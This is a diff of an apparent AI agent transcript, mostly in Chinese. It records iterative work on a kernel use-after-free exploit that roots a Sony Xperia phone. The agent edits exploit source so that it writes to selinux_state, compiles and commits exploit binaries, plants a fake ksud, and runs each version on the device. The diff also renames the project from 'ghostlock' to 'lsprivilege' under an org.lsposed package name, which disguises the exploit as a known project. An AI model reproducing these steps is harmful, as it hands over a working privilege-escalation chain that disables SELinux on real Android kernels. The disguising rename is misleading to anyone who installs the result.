 > - Ran `adb shell 'echo live=1 uptime=$(cut -d" " -f1 /proc/uptime); cat /sys/fs/selinux/enforce 2>/dev/null || echo enforce-unreadable; service check package; su -c id 2>&1 || true'`
 >
 > </details>
@@ -3746,8 +3746,8 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > - Ran `adb reboot`
 > - Ran `set -o pipefail
-> adb shell 'run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log'
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v5-bounded-w1 2>&1'" | tee runlogs/xperia_v5_bounded_isolated.log`
+> adb shell 'run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log'
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v5-bounded-w1 2>&1'" | tee runlogs/xperia_v5_bounded_isolated.log`
 > - Ran `adb wait-for-device; for i in $(seq 1 90); do B=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); [ "$B" = 1 ] && break; sleep 1; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime; cat /sys/fs/selinux/enforce 2>/dev/null || true'`
 >
 > </details>
@@ -3758,7 +3758,7 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 请解锁手机；之后我会移除假 `ksud`，用 V5 加载真实 KernelSU。
 
 > 已解锁
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>16 previous messages</summary>
 
@@ -3768,10 +3768,10 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 >
 > - Ran `adb wait-for-device
 > for i in $(seq 1 20); do CE=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$CE" = true ] && break; sleep 1; done
-> adb shell 'run-as com.ghostlock.app rm -f files/ksud files/.ghostlock_ksu.log; echo ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); find /data/app -path "*/me.weishu.kernelsu.pr*/lib/arm64/libksud.so" -o -path "*/me.weishu.kernelsu-*/lib/arm64/libksud.so" 2>/dev/null | head -5'`
+> adb shell 'run-as org.lsposed.lsprivilege rm -f files/ksud files/.lsprivilege_ksu.log; echo ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); find /data/app -path "*/me.weishu.kernelsu.pr*/lib/arm64/libksud.so" -o -path "*/me.weishu.kernelsu-*/lib/arm64/libksud.so" 2>/dev/null | head -5'`
 > - Ran `adb shell 'pm list packages | grep -E "kernelsu|resukisu|kow"; dumpsys package me.weishu.kernelsu.pr | sed -n "s/^[[:space:]]*legacyNativeLibraryDir=//p" | head -1; dumpsys package me.weishu.kernelsu | sed -n "s/^[[:space:]]*legacyNativeLibraryDir=//p" | head -1'`
-> - Ran `adb shell 'U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; if [ "$S" -lt 75 ]; then sleep $((75-S)); fi; echo uptime=$(cut -d" " -f1 /proc/uptime); run-as com.ghostlock.app ls -l files/ghostlock-v5-bounded-w1'`
-> - Ran `adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime); su -c "id; cat /sys/fs/selinux/enforce; grep ^kernelsu /proc/modules; ps -A -o PID,PPID,USER,NAME | grep -E \"ghost|ksud\""; run-as com.ghostlock.app cat files/.ghostlock_ksu.log'`
+> - Ran `adb shell 'U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; if [ "$S" -lt 75 ]; then sleep $((75-S)); fi; echo uptime=$(cut -d" " -f1 /proc/uptime); run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v5-bounded-w1'`
+> - Ran `adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime); su -c "id; cat /sys/fs/selinux/enforce; grep ^kernelsu /proc/modules; ps -A -o PID,PPID,USER,NAME | grep -E \"ghost|ksud\""; run-as org.lsposed.lsprivilege cat files/.lsprivilege_ksu.log'`
 >
 > </details>
 >
@@ -3789,7 +3789,7 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 >
 > <details><summary>Explored a file, ran 4 commands</summary>
 >
-> - Ran `adb shell 'su -c "echo ---processes---; ps -AZ | grep -E \\\"system_server|zygote|ghostlock\\\"; echo ---crash-buffer---; logcat -b crash -d -t 300; echo ---dropbox---; dumpsys dropbox --print system_server_crash 2>&1 | tail -200; echo ---tombstones---; ls -lt /data/tombstones 2>&1 | head -20; echo ---pstore---; ls -la /sys/fs/pstore 2>&1"'`
+> - Ran `adb shell 'su -c "echo ---processes---; ps -AZ | grep -E \\\"system_server|zygote|lsprivilege\\\"; echo ---crash-buffer---; logcat -b crash -d -t 300; echo ---dropbox---; dumpsys dropbox --print system_server_crash 2>&1 | tail -200; echo ---tombstones---; ls -lt /data/tombstones 2>&1 | head -20; echo ---pstore---; ls -la /sys/fs/pstore 2>&1"'`
 >
 > - Ran `rg -n "close_reclaim|reclaim_sv|skb_buf|clear_pselect_write|cleanup_page_prepare_state" src/core/{main.c,util.c,fops.c,common.h}`
 >
@@ -3802,13 +3802,13 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 > </details>
 >
 > - Ran `mkdir -p runlogs/evidence
-> adb shell 'su -c "tar -czf /data/local/tmp/ghostlock-tombstones.tgz /data/tombstones /data/system/dropbox 2>/dev/null; chmod 644 /data/local/tmp/ghostlock-tombstones.tgz; logcat -b all -d > /data/local/tmp/ghostlock-logcat.txt; chmod 644 /data/local/tmp/ghostlock-logcat.txt"'
-> adb pull /data/local/tmp/ghostlock-tombstones.tgz runlogs/evidence/ >/dev/null
-> adb pull /data/local/tmp/ghostlock-logcat.txt runlogs/evidence/ >/dev/null
+> adb shell 'su -c "tar -czf /data/local/tmp/lsprivilege-tombstones.tgz /data/tombstones /data/system/dropbox 2>/dev/null; chmod 644 /data/local/tmp/lsprivilege-tombstones.tgz; logcat -b all -d > /data/local/tmp/lsprivilege-logcat.txt; chmod 644 /data/local/tmp/lsprivilege-logcat.txt"'
+> adb pull /data/local/tmp/lsprivilege-tombstones.tgz runlogs/evidence/ >/dev/null
+> adb pull /data/local/tmp/lsprivilege-logcat.txt runlogs/evidence/ >/dev/null
 > ls -lh runlogs/evidence/*
 > shasum -a 256 runlogs/evidence/*`
 >
-> - Ran `rg -n "09-10 09:24:(3[5-9]|4[0-9])|lowmemory|lmkd|KernelSU|kernelsu|selinux|system_server.*died|Watchdog" runlogs/evidence/ghostlock-logcat.txt | head -500 > /tmp/incident.txt
+> - Ran `rg -n "09-10 09:24:(3[5-9]|4[0-9])|lowmemory|lmkd|KernelSU|kernelsu|selinux|system_server.*died|Watchdog" runlogs/evidence/lsprivilege-logcat.txt | head -500 > /tmp/incident.txt
 > sed -n '1,260p' /tmp/incident.txt`
 >
 > </details>
@@ -3826,9 +3826,9 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 >
 > - Ran `find "$HOME/Downloads" -type f \( -iname 'Image' -o -iname 'Image.gz' -o -iname 'boot*.img' -o -iname 'boot*.sin' \) -print | head -100`
 >
-> - Ran `find "$HOME/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178" -maxdepth 3 -type f -print -exec file {} \;`
+> - Ran `find "$HOME/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178" -maxdepth 3 -type f -print -exec file {} \;`
 >
-> - Ran `IMG="$HOME/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image"; stat -f '%z bytes' "$IMG"; xxd -g1 -l 64 -s 0x2daad70 "$IMG"; xxd -g4 -l 32 -s 0x2daad88 "$IMG"`
+> - Ran `IMG="$HOME/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image"; stat -f '%z bytes' "$IMG"; xxd -g1 -l 64 -s 0x2daad70 "$IMG"; xxd -g4 -l 32 -s 0x2daad88 "$IMG"`
 >
 > Searched the web for `site:android.googlesource.com/kernel/common android13-5.15 struct selinux_state policycap initialized enforcing ...`
 >
@@ -3861,19 +3861,19 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 >
 > - Ran `adb reboot`
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v5-bounded-w1 2>&1'" | tee runlogs/xperia_v5_bounded_kernelsu.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v5-bounded-w1 2>&1'" | tee runlogs/xperia_v5_bounded_kernelsu.log`
 > - Ran `python3 - <<'PY'
 > import shutil
 > from pathlib import Path
-> p=Path('/tmp/ghostlock-main-src')
+> p=Path('/tmp/lsprivilege-main-src')
 > if p.exists(): shutil.rmtree(p)
 > p.mkdir()
 > PY
-> git archive main | tar -x -C /tmp/ghostlock-main-src
-> rg -n 'sleep\(2\)|w1_attempts|EMPTY_ZERO_PAGE' /tmp/ghostlock-main-src/src/core/main.c /tmp/ghostlock-main-src/src/core/util.c | tail -20`
+> git archive main | tar -x -C /tmp/lsprivilege-main-src
+> rg -n 'sleep\(2\)|w1_attempts|EMPTY_ZERO_PAGE' /tmp/lsprivilege-main-src/src/core/main.c /tmp/lsprivilege-main-src/src/core/util.c | tail -20`
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/tmp/ghostlock-main-src/src/core/main.c')
+> p=Path('/tmp/lsprivilege-main-src/src/core/main.c')
 > s=p.read_text()
 > old='  sleep(2);\n  TIMER("exploit complete");'
 > new='  /* Dispatch policy recovery immediately after W2. */\n  TIMER("exploit complete");'
@@ -3881,24 +3881,24 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 > p.write_text(s.replace(old,new,1))
 > PY
 > CC="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android35-clang"
-> cd /tmp/ghostlock-main-src
-> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/ghostlock-v6-safe-zero
-> file /tmp/ghostlock-v6-safe-zero
-> shasum -a 256 /tmp/ghostlock-v6-safe-zero
-> strings /tmp/ghostlock-v6-safe-zero | rg -m2 'stable writable zero page|resident writer'`
+> cd /tmp/lsprivilege-main-src
+> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/lsprivilege-v6-safe-zero
+> file /tmp/lsprivilege-v6-safe-zero
+> shasum -a 256 /tmp/lsprivilege-v6-safe-zero
+> strings /tmp/lsprivilege-v6-safe-zero | rg -m2 'stable writable zero page|resident writer'`
 > - Wrote `./repro/xperia-first-success/README.md` (+7 -0)
 > - Wrote `./repro/xperia-first-success/v5-kernelsu-incident.md` (+18 -0)
-> - Ran `cp /tmp/ghostlock-v6-safe-zero repro/xperia-first-success/ghostlock-v6-safe-zero
-> chmod 755 repro/xperia-first-success/ghostlock-v6-safe-zero
+> - Ran `cp /tmp/lsprivilege-v6-safe-zero repro/xperia-first-success/lsprivilege-v6-safe-zero
+> chmod 755 repro/xperia-first-success/lsprivilege-v6-safe-zero
 > git switch -c xperia-safe-zero-page
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/v5-kernelsu-incident.md repro/xperia-first-success/ghostlock-v6-safe-zero
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/v5-kernelsu-incident.md repro/xperia-first-success/lsprivilege-v6-safe-zero
 > git commit -m 'Add safe zero-page Xperia root experiment'
 > git status --short
 > adb devices -l`
 > - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime; service check package'`
 > - Ran `for i in $(seq 1 60); do B=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); [ "$B" = 1 ] && break; sleep 1; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime'`
-> - Ran `adb push repro/xperia-first-success/ghostlock-v6-safe-zero /data/local/tmp/ghostlock-v6-safe-zero >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v6-safe-zero; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v6-safe-zero files/ghostlock-v6-safe-zero; run-as com.ghostlock.app chmod 755 files/ghostlock-v6-safe-zero; run-as com.ghostlock.app rm -f files/ksud files/.ghostlock_ksu.log; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
+> - Ran `adb push repro/xperia-first-success/lsprivilege-v6-safe-zero /data/local/tmp/lsprivilege-v6-safe-zero >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v6-safe-zero; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v6-safe-zero files/lsprivilege-v6-safe-zero; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v6-safe-zero; run-as org.lsposed.lsprivilege rm -f files/ksud files/.lsprivilege_ksu.log; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
 >
 > </details>
 >
@@ -3908,7 +3908,7 @@ V5 已证明快速恢复 enforcing 可以避免卡 logo，提交为 `1db65d0`。
 >
 > - Ran `adb shell 'U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((75-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v6-safe-zero 2>&1'" | tee runlogs/xperia_v6_safe_zero_kernelsu.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v6-safe-zero 2>&1'" | tee runlogs/xperia_v6_safe_zero_kernelsu.log`
 > - Ran `adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime); cat /sys/fs/selinux/enforce 2>/dev/null || true; service check package; logcat -b crash -d -t 10 | head'`
 >
 > </details>
@@ -3928,7 +3928,7 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 请解锁手机，我会自动等待开机稳定后重试 V6。
 
 > 解锁了
-> [@README.md](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/README.md)
+> [@README.md](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/README.md)
 
 <details><summary>10 previous messages</summary>
 
@@ -3938,8 +3938,8 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 >
 > - Ran `adb wait-for-device
 > for i in $(seq 1 20); do CE=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$CE" = true ] && break; sleep 1; done
-> adb shell 'echo ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); run-as com.ghostlock.app ls -l files/ghostlock-v6-safe-zero; run-as com.ghostlock.app rm -f files/ksud files/.ghostlock_ksu.log; pm path me.weishu.kernelsu'`
-> - Ran `adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime); service check activity; service check package; su -c "id; cat /sys/fs/selinux/enforce; grep ^kernelsu /proc/modules"; run-as com.ghostlock.app cat files/.ghostlock_ksu.log; logcat -b crash -d -t 20 | head -5'`
+> adb shell 'echo ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v6-safe-zero; run-as org.lsposed.lsprivilege rm -f files/ksud files/.lsprivilege_ksu.log; pm path me.weishu.kernelsu'`
+> - Ran `adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime); service check activity; service check package; su -c "id; cat /sys/fs/selinux/enforce; grep ^kernelsu /proc/modules"; run-as org.lsposed.lsprivilege cat files/.lsprivilege_ksu.log; logcat -b crash -d -t 20 | head -5'`
 > - Ran `adb shell "su -c 'logcat -b crash -d -t 2000'" > /tmp/v6-crash.txt
 > rg -n 'fault addr|invalid reference|GC tried|Cmdline:|system_server' /tmp/v6-crash.txt | tail -120`
 >
@@ -3953,10 +3953,10 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 >
 > - Ran `adb reboot`
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v6-safe-zero 2>&1'" | tee runlogs/xperia_v6_safe_zero_retry2.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v6-safe-zero 2>&1'" | tee runlogs/xperia_v6_safe_zero_retry2.log`
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> u=Path('/tmp/ghostlock-main-src/src/core/util.c')
+> u=Path('/tmp/lsprivilege-main-src/src/core/util.c')
 > s=u.read_text()
 > old='''        fake_right = active_offsets && active_offsets->mcast_waiter_off
 >                          ? data_addr(EMPTY_ZERO_PAGE)
@@ -3967,7 +3967,7 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 >                          : base + 0x100;'''
 > assert old in s
 > u.write_text(s.replace(old,new,1))
-> m=Path('/tmp/ghostlock-main-src/src/core/main.c')
+> m=Path('/tmp/lsprivilege-main-src/src/core/main.c')
 > s=m.read_text()
 > old='''       "fi\\n"
 >        "if grep -q '^kernelsu[[:space:]]' /proc/modules 2>/dev/null; then\\n"'''
@@ -3979,24 +3979,24 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 > m.write_text(s.replace(old,new,1))
 > PY
 > CC="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android35-clang"
-> cd /tmp/ghostlock-main-src
-> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/ghostlock-v7-bss-child
-> shasum -a 256 /tmp/ghostlock-v7-bss-child
-> strings /tmp/ghostlock-v7-bss-child | rg -m2 'checkreqprot|stable writable zero page'`
+> cd /tmp/lsprivilege-main-src
+> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/lsprivilege-v7-bss-child
+> shasum -a 256 /tmp/lsprivilege-v7-bss-child
+> strings /tmp/lsprivilege-v7-bss-child | rg -m2 'checkreqprot|stable writable zero page'`
 > - Ran `tail -25 repro/xperia-first-success/README.md`
 > - Wrote `./repro/xperia-first-success/README.md` (+6 -0)
 > - Ran `git show main:src/core/util.c > /tmp/v7-util.orig
 > git show main:src/core/main.c > /tmp/v7-main.orig
-> { diff -u --label a/src/core/util.c --label b/src/core/util.c /tmp/v7-util.orig /tmp/ghostlock-main-src/src/core/util.c || true; diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v7-main.orig /tmp/ghostlock-main-src/src/core/main.c || true; } > repro/xperia-first-success/v7-bss-child.patch
-> cp /tmp/ghostlock-v7-bss-child repro/xperia-first-success/ghostlock-v7-bss-child
-> chmod 755 repro/xperia-first-success/ghostlock-v7-bss-child
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/v7-bss-child.patch repro/xperia-first-success/ghostlock-v7-bss-child
+> { diff -u --label a/src/core/util.c --label b/src/core/util.c /tmp/v7-util.orig /tmp/lsprivilege-main-src/src/core/util.c || true; diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v7-main.orig /tmp/lsprivilege-main-src/src/core/main.c || true; } > repro/xperia-first-success/v7-bss-child.patch
+> cp /tmp/lsprivilege-v7-bss-child repro/xperia-first-success/lsprivilege-v7-bss-child
+> chmod 755 repro/xperia-first-success/lsprivilege-v7-bss-child
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/v7-bss-child.patch repro/xperia-first-success/lsprivilege-v7-bss-child
 > git commit -m 'Keep Xperia W1 writes off the global zero page'
 > git status --short`
 > - Ran `adb wait-for-device; for i in $(seq 1 100); do B=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); [ "$B" = 1 ] && break; sleep 1; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime'`
-> - Ran `adb push repro/xperia-first-success/ghostlock-v7-bss-child /data/local/tmp/ghostlock-v7-bss-child >/dev/null
-> adb push /tmp/ghostlock-fake-ksud /data/local/tmp/ghostlock-fake-ksud >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v7-bss-child /data/local/tmp/ghostlock-fake-ksud; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v7-bss-child files/ghostlock-v7-bss-child; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-fake-ksud files/ksud; run-as com.ghostlock.app chmod 755 files/ghostlock-v7-bss-child files/ksud; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
+> - Ran `adb push repro/xperia-first-success/lsprivilege-v7-bss-child /data/local/tmp/lsprivilege-v7-bss-child >/dev/null
+> adb push /tmp/lsprivilege-fake-ksud /data/local/tmp/lsprivilege-fake-ksud >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v7-bss-child /data/local/tmp/lsprivilege-fake-ksud; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v7-bss-child files/lsprivilege-v7-bss-child; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-fake-ksud files/ksud; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v7-bss-child files/ksud; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
 >
 > </details>
 >
@@ -4006,26 +4006,26 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 >
 > - Ran `adb shell 'U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((75-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v7-bss-child 2>&1'" | tee runlogs/xperia_v7_bss_isolated.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v7-bss-child 2>&1'" | tee runlogs/xperia_v7_bss_isolated.log`
 >
 > </details>
 >
 > V7 的 BSS 地址并非空闲 scratch；W2 成功后设备立即重启，说明该写回破坏了真实内核全局对象。这个方向已排除。
 >
-> 更安全的 V8 不再提供 promoted child：W1 改用现有的 leaf-zero 路径，直接向 `selinux_state` 写 0，因此不会把目标地址反写到任何页面。该路径已被 GhostLock 的 W3 用于清零字段，但尚未在 Xperia W1 上验证。下一步先做 W1-only 验证。
+> 更安全的 V8 不再提供 promoted child：W1 改用现有的 leaf-zero 路径，直接向 `selinux_state` 写 0，因此不会把目标地址反写到任何页面。该路径已被 LSPrivilege 的 W3 用于清零字段，但尚未在 Xperia W1 上验证。下一步先做 W1-only 验证。
 >
 > <details><summary>Edited a file, explored a file, ran 5 commands</summary>
 >
 > <details><summary>Explored a file</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
 >
 > </details>
 >
-> - Ran `git show main:src/core/util.c > /tmp/ghostlock-main-src/src/core/util.c
+> - Ran `git show main:src/core/util.c > /tmp/lsprivilege-main-src/src/core/util.c
 > python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/tmp/ghostlock-main-src/src/core/main.c')
+> p=Path('/tmp/lsprivilege-main-src/src/core/main.c')
 > s=p.read_text()
 > old='''        verify_selinux_stage, NULL, 0);'''
 > new='''        verify_selinux_stage, NULL, 1);'''
@@ -4033,17 +4033,17 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 > p.write_text(s.replace(old,new,1))
 > PY
 > CC="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android35-clang"
-> cd /tmp/ghostlock-main-src
-> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/ghostlock-v8-leaf-zero
-> shasum -a 256 /tmp/ghostlock-v8-leaf-zero`
+> cd /tmp/lsprivilege-main-src
+> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/lsprivilege-v8-leaf-zero
+> shasum -a 256 /tmp/lsprivilege-v8-leaf-zero`
 >
 > - Wrote `./repro/xperia-first-success/README.md` (+5 -0)
 >
 > - Ran `git show main:src/core/main.c > /tmp/v8-main.orig
-> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v8-main.orig /tmp/ghostlock-main-src/src/core/main.c || true; } > repro/xperia-first-success/v8-leaf-zero.patch
-> cp /tmp/ghostlock-v8-leaf-zero repro/xperia-first-success/ghostlock-v8-leaf-zero
-> chmod 755 repro/xperia-first-success/ghostlock-v8-leaf-zero
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/v8-leaf-zero.patch repro/xperia-first-success/ghostlock-v8-leaf-zero
+> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v8-main.orig /tmp/lsprivilege-main-src/src/core/main.c || true; } > repro/xperia-first-success/v8-leaf-zero.patch
+> cp /tmp/lsprivilege-v8-leaf-zero repro/xperia-first-success/lsprivilege-v8-leaf-zero
+> chmod 755 repro/xperia-first-success/lsprivilege-v8-leaf-zero
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/v8-leaf-zero.patch repro/xperia-first-success/lsprivilege-v8-leaf-zero
 > git commit -m 'Try leaf zero write for Xperia SELinux stage'
 > adb devices -l`
 >
@@ -4051,9 +4051,9 @@ V6 首次测试未命中 W1，但安全退出，系统和 SELinux 均正常。�
 >
 > - Ran `for i in $(seq 1 60); do B=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); [ "$B" = 1 ] && break; sleep 1; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime'`
 >
-> - Ran `adb push repro/xperia-first-success/ghostlock-v8-leaf-zero /data/local/tmp/ghostlock-v8-leaf-zero >/dev/null
-> adb push /tmp/ghostlock-fake-ksud /data/local/tmp/ghostlock-fake-ksud >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v8-leaf-zero /data/local/tmp/ghostlock-fake-ksud; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v8-leaf-zero files/ghostlock-v8-leaf-zero; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-fake-ksud files/ksud; run-as com.ghostlock.app chmod 755 files/ghostlock-v8-leaf-zero files/ksud; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((75-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
